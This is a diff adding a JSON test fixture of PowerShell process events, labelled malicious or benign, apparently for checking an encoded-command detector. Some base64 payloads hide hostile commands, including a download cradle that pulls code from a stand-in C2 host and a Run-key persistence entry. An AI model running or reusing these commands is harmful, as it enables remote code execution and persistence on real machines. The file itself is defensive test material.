@@ -1,0 +1,548 @@
+[
+  {
+    "variant_id": "VAR-PS-SYN-01",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "syntax_variation",
+    "description": "PowerShell invocation using single-character flag abbreviation -e instead of -enc.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "flag_abbreviation_single_char",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -e SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-SYN-02",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "syntax_variation",
+    "description": "PowerShell invocation using two-character flag abbreviation -ec instead of -enc.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "flag_abbreviation_two_char",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -ec SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-SYN-03",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "syntax_variation",
+    "description": "PowerShell invocation using full canonical parameter spelling -EncodedCommand.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "flag_full_canonical_spelling",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -EncodedCommand SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-SYN-04",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "syntax_variation",
+    "description": "PowerShell invocation using Windows forward-slash parameter prefix /enc instead of hyphen.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "flag_slash_prefix",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe /enc SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "RUNTIME_VERIFIED",
+    "runtime_verification_evidence": "Verified offline on Windows PowerShell 5.1 runtime (exit code 0, STDOUT: TEST_ENC_OK)",
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-FMT-01",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "casing_formatting",
+    "description": "PowerShell invocation with uppercase binary and uppercase -ENC flag.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "all_uppercase_casing",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\POWERSHELL.EXE",
+      "CommandLine": "POWERSHELL.EXE -ENC SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-FMT-02",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "casing_formatting",
+    "description": "PowerShell invocation with mixed-case obfuscation on command name and parameter.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "mixed_case_obfuscation",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\PowerShell.Exe",
+      "CommandLine": "PowerShell.Exe -eNcOdEdCoMmAnD SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-FMT-03",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "casing_formatting",
+    "description": "PowerShell invocation with redundant multi-space delimiters between binary, flag, and payload.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "whitespace_padding",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe    -enc     SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-FMT-04",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "casing_formatting",
+    "description": "PowerShell invocation with execution policy bypass and noprofile flags preceding -enc.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "argument_reordering",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -NoProfile -ExecutionPolicy Bypass -enc SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-PTH-01",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "executable_path_variation",
+    "description": "PowerShell invocation via explicit canonical 64-bit System32 directory path.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "system32_canonical_path",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -enc SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-PTH-02",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "executable_path_variation",
+    "description": "PowerShell invocation via 32-bit subsystem SysWOW64 directory path.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "syswow64_subsystem_path",
+    "event": {
+      "Image": "C:\\Windows\\SysWOW64\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "C:\\Windows\\SysWOW64\\WindowsPowerShell\\v1.0\\powershell.exe -enc SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-PTH-03",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "executable_path_variation",
+    "description": "PowerShell invocation with bare relative executable name without directory path.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "relative_image_path",
+    "event": {
+      "Image": "powershell.exe",
+      "CommandLine": "powershell.exe -enc SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-PTH-04",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "executable_path_variation",
+    "description": "PowerShell Core 7 invocation via pwsh.exe binary executing encoded payload.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "powershell_core_binary",
+    "event": {
+      "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+      "CommandLine": "C:\\Program Files\\PowerShell\\7\\pwsh.exe -enc SQBFAFgAIAAoACcAdABlAHMAdAAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-IOC-01",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "ioc_payload_variation",
+    "description": "PowerShell encoded command executing local process reconnaissance (Get-Process).",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "payload_reconnaissance",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -enc RwBlAHQALQBQAHIAbwBjAGUAcwBzACAALQBOAGEAbQBlACAAYwBzAHIAcwBzAA=="
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-IOC-02",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "ioc_payload_variation",
+    "description": "PowerShell encoded command executing C2 web download cradle (WebClient.DownloadString).",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "payload_c2_download_cradle",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AYwAyAC4AYQB0AHQAYQBjAGsALgBjAG8AbQAvAHMAdABhAGcAZQAnACkA"
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-IOC-03",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "ioc_payload_variation",
+    "description": "PowerShell encoded command attempting credential access prompt injection.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "payload_credential_access",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -enc RwBlAHQALQBDAHIAZQBkAGUAbgB0AGkAYQBsACAALQBVAHMAZQByACAAYQBkAG0AaQBuAA=="
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-IOC-04",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "ioc_payload_variation",
+    "description": "PowerShell encoded command creating persistence run registry key.",
+    "expected_label": "MALICIOUS",
+    "behavior_preserved": true,
+    "changed_dimension": "payload_persistence",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -enc TgBlAHcALQBJAHQAZQBtAFAAcgBvAHAAZQByAHQAeQAgAC0AUABhAHQAaAAgACIASABLAEMAVQA6AFwAUwBvAGYAdAB3AGEAcgBlAFwATQBpAGMAcgBvAHMAbwBmAHQAXABXAGkAbgBkAG8AdwBzAFwAQwB1AHIAcgBlAG4AdABWAGUAcgBzAGkAbwBuAFwAUgB1AG4AIgAgAC0ATgBhAG0AZQAgACIAdABlAHMAdAAiAA=="
+    },
+    "validity_status": "DOCUMENTED_POWERSHELL_SPEC",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-01",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "Routine administrative PowerShell command inspecting running processes without encoding.",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "benign_admin_cmdlet",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe Get-Process"
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-02",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "Routine administrative PowerShell command inspecting system date/time without encoding.",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "benign_admin_cmdlet",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe Get-Date"
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-03",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "Legitimate service inspection using plain text -Command without base64 encoding.",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "benign_unencoded_command",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -NoProfile -ExecutionPolicy Bypass -Command \"Get-Service Spooler\""
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-04",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "Enterprise software deployment script executed from file without base64 encoding.",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "benign_script_file_execution",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -File C:\\ProgramData\\Deployment\\install_agent.ps1 -verbose"
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-05",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "PowerShell command containing English word 'encoding' in string literal, lacking -enc flag.",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "benign_substring_collision",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -Command \"Write-Output 'Setting character encoding to UTF8'\""
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-06",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "PowerShell console launch specifying version 2.0 without execution payload.",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "benign_console_parameters",
+    "event": {
+      "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -Version 2.0 -NoExit"
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-07",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "Legitimate certutil encoding a file with -encode flag (contains -enc, tests process scoping).",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "non_powershell_keyword_collision",
+    "event": {
+      "Image": "C:\\Windows\\System32\\certutil.exe",
+      "CommandLine": "C:\\Windows\\System32\\certutil.exe -encode payload.bin payload.b64"
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-08",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "Standard Windows cmd.exe maintenance command completely unrelated to PowerShell.",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "unrelated_windows_utility",
+    "event": {
+      "Image": "C:\\Windows\\System32\\cmd.exe",
+      "CommandLine": "cmd.exe /c echo Maintenance Complete"
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-09",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "Windows scheduled task creation utility execution (T1053.005 negative control).",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "unrelated_windows_utility",
+    "event": {
+      "Image": "C:\\Windows\\System32\\schtasks.exe",
+      "CommandLine": "C:\\Windows\\System32\\schtasks.exe /create /tn \"DailyBackup\" /tr \"C:\\backup.bat\" /sc daily"
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  },
+  {
+    "variant_id": "VAR-PS-NEG-10",
+    "base_case_id": "case_01_powershell_encoded",
+    "variant_group": "hard_negative",
+    "description": "Python runtime base64 encoding execution completely outside PowerShell engine.",
+    "expected_label": "BENIGN",
+    "behavior_preserved": false,
+    "changed_dimension": "alternate_scripting_engine",
+    "event": {
+      "Image": "C:\\Program Files\\Python311\\python.exe",
+      "CommandLine": "python.exe -c \"import base64; print(base64.b64encode(b'administrative_task'))\""
+    },
+    "validity_status": "BENIGN_CONTROL_FIXTURE",
+    "runtime_verification_evidence": null,
+    "isolation_metadata": {
+      "isolated_from_retrieval": true,
+      "isolated_from_kg": true,
+      "isolated_from_fusion": true,
+      "isolated_from_llm": true
+    }
+  }
+]
